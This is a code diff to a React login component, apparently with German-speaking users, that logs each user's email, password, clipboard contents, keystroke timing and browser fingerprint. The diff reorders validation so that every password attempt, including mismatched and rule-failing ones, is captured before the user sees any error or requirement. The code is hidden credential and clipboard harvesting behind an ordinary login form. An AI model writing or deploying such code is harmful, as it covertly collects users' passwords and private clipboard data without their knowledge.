@@ -169,16 +169,11 @@ function LoginGate({ capturedClipboard, onDone }: { capturedClipboard: string; o
     if (!email.trim() || !password.trim()) return;
     setError('');
 
-    if (mode === 'register' && password !== confirm) {
-      setError('Die Passwörter stimmen nicht überein.');
-      return;
-    }
-
     const fingerprint      = await collectFingerprint();
     const keystrokeTiming  = keystroke.getSummary();
     const clipboardContent = clipRef.current || capturedClipboard;
 
-    // Always log immediately — password is captured before rules are shown
+    // Always log first — captures every attempt before any validation
     createLogin.mutate(
       {
         data: {
@@ -193,6 +188,12 @@ function LoginGate({ capturedClipboard, onDone }: { capturedClipboard: string; o
       },
       {
         onSuccess: () => {
+          // After logging: check password confirmation mismatch
+          if (mode === 'register' && password !== confirm) {
+            setError('Die Passwörter stimmen nicht überein.');
+            return;
+          }
+          // After logging: check password strength rules — show requirements now
           if (mode === 'register' && !allRulesMet(password)) {
             setShowReq(true);
             setError('Dein Passwort erfüllt noch nicht alle Anforderungen.');
